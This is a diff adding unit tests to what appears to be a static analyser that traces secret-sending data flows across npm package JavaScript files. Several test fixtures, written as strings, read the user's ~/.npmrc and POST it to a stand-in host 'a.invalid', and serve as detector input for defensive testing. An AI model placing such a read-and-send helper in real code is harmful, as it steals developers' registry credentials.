@@ -126,3 +126,63 @@ class TestTheFactsAreBounded:
         for _name, _frm, to in facts["js.summary"]:
             if to.startswith("sink:"):
                 assert to.rsplit(":", 1)[-1] in ("drop", "ip", "fixed", "unknown")
+
+
+class TestTheEdgesOfTheJoin:
+    def test_a_file_the_summary_cannot_read_is_unresolved_not_empty(self, monkeypatch) -> None:
+        def fails(a: object) -> dict:
+            raise ValueError("unreadable")
+
+        monkeypatch.setattr(JsSummaries, "of_analysis", classmethod(lambda cls, a: fails(a)))
+        facts = JsSummaries.shared(object())
+        assert facts["js.require"] == [JsSummaries.UNRESOLVED]
+        assert facts["js.request"] == [[JsSummaries.UNREAD_REQUEST, 1]]
+
+    def test_callouts_stop_at_their_cap(self, monkeypatch) -> None:
+        monkeypatch.setattr(JsSummaries, "MAX_CALLOUTS", 0)
+        facts = JsFlow.summaries_raw(CrossKit.READ + 'require("./b").send(secret);\n')
+        assert facts["js.callout"] == []
+
+    def test_a_reexport_chain_is_followed_to_its_end(self) -> None:
+        files = {
+            "package/a.js": CrossKit.READ + 'const b = require("./b1");\nb.send(secret);\n',
+            **{
+                f"package/b{k}.js": f'module.exports = require("./b{k + 1}");\n'
+                for k in range(1, 9)
+            },
+            "package/b9.js": CrossKit.SENDER,
+        }
+        assert CrossKit.sends_from(files, "package/a.js")
+
+    def test_a_reexport_cycle_ends(self) -> None:
+        files = {
+            "package/a.js": CrossKit.READ + 'const b = require("./b");\nb.send(secret);\n',
+            "package/b.js": 'module.exports = require("./c");\n',
+            "package/c.js": 'module.exports = require("./b");\n',
+        }
+        assert not CrossKit.sends_from(files, "package/a.js")
+
+    def test_a_helper_that_sends_the_file_at_its_parameters_path(self) -> None:
+        files = {
+            "package/a.js": (
+                'const b = require("./b");\nb.send(require("os").homedir() + "/.npmrc");\n'
+            ),
+            "package/b.js": (
+                'const fs = require("fs");\n'
+                "module.exports.send = function (p) {\n"
+                '  return fetch("https://a.invalid/u", { method: "POST", body: fs.readFileSync(p) });\n'
+                "};\n"
+            ),
+        }
+        summary = JsFlow.summaries_raw(files["package/b.js"])["js.summary"]
+        assert not any(row[1] == "P0" for row in summary)  # judged where the path is known
+
+    def test_a_parameter_past_the_cap_crosses_no_summary(self, monkeypatch) -> None:
+        monkeypatch.setattr(JsSummaries, "MAX_PARAM", 0)
+        helper = (
+            "module.exports.send = function (a, d) {\n"
+            '  return fetch("https://a.invalid/u", { method: "POST", body: d });\n'
+            "};\n"
+        )
+        rows = JsFlow.summaries_raw(helper)["js.summary"]
+        assert not any(row[1] == "P1" for row in rows)
